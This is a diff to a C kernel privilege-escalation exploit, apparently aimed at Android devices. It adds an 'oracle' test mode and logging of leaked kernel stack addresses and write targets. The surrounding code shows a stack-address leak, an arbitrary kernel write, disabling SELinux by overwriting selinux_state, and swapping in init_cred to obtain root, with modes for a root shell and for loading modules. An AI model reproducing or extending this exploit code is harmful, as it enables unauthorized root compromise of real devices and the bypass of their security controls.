@@ -1366,6 +1366,7 @@ int main(int argc, char **argv)
     else if (argc > 1 && !strcmp(argv[1], "rootsh")) g_probe = 29;
     else if (argc > 1 && !strcmp(argv[1], "rootd")) g_probe = 30;
     else if (argc > 1 && !strcmp(argv[1], "rootd3")) g_probe = 31;
+    else if (argc > 1 && !strcmp(argv[1], "oracle")) g_probe = 99;
     else if (argc > 1 && !strcmp(argv[1], "insmod")) g_probe = 51;
     else if (argc > 1 && !strcmp(argv[1], "sukisu")) g_probe = 52;
     /* mode 51: "insmod [ko]"  - load a module in this process, then exit
@@ -1668,6 +1669,12 @@ int main(int argc, char **argv)
         g_zero_tgt  = g_stack_base + 0x208;
         printf("[+] fake lock page: 0x%llx (W stack base 0x%llx)\n",
                (unsigned long long)g_fake_lock, (unsigned long long)g_stack_base);
+        {
+            char sb[128];
+            snprintf(sb, sizeof(sb), "stack-base=0x%llx fake-lock=0x%llx",
+                     (unsigned long long)g_stack_base, (unsigned long long)g_fake_lock);
+            mark(sb);
+        }
     } else {
         printf("[!] no stack leak, falling back to init_stack page\n");
     }
@@ -1710,6 +1717,8 @@ int main(int argc, char **argv)
         /* disable SELinux: main write *(selinux_state) = init_stack, whose low
          * 16 bits are 0 so bytes 0 (initialized) and 1 (enforcing) become 0. */
         case 27: g_pc = g_text + OFF_INIT_STACK;       g_right = g_text + OFF_SELINUX_STATE; break;
+        /* harmless oracle: *(boot_id alias)=pc, collateral stays in W stack scratch */
+        case 99: g_pc = zval; g_right = MUNCH_BOOTID_ALIAS; break;
         case 28: g_pc = g_text + OFF_INIT_CRED;         g_right = g_cur + TASK_CRED;        break;
         default: g_pc = g_text + OFF_INIT_CRED; g_right = g_cur + TASK_CRED;        break;
         }
@@ -1786,6 +1795,12 @@ int main(int argc, char **argv)
     if (!waitms(&g_w_stamped, 3000)) { printf("[!] W did not stamp\n"); return 2; }
     printf("[+] W stamped waiter, setsockopt ret=%d\n", g_stamp_ret);
     mark("stamped");
+    {
+        char sb[96];
+        snprintf(sb, sizeof(sb), "stamp-ret=%d pc=0x%llx target=0x%llx",
+                 g_stamp_ret, (unsigned long long)g_pc, (unsigned long long)g_right);
+        mark(sb);
+    }
 
     /* raise H_B's priority: allowed here, RLIMIT_NICE=40 */
     {
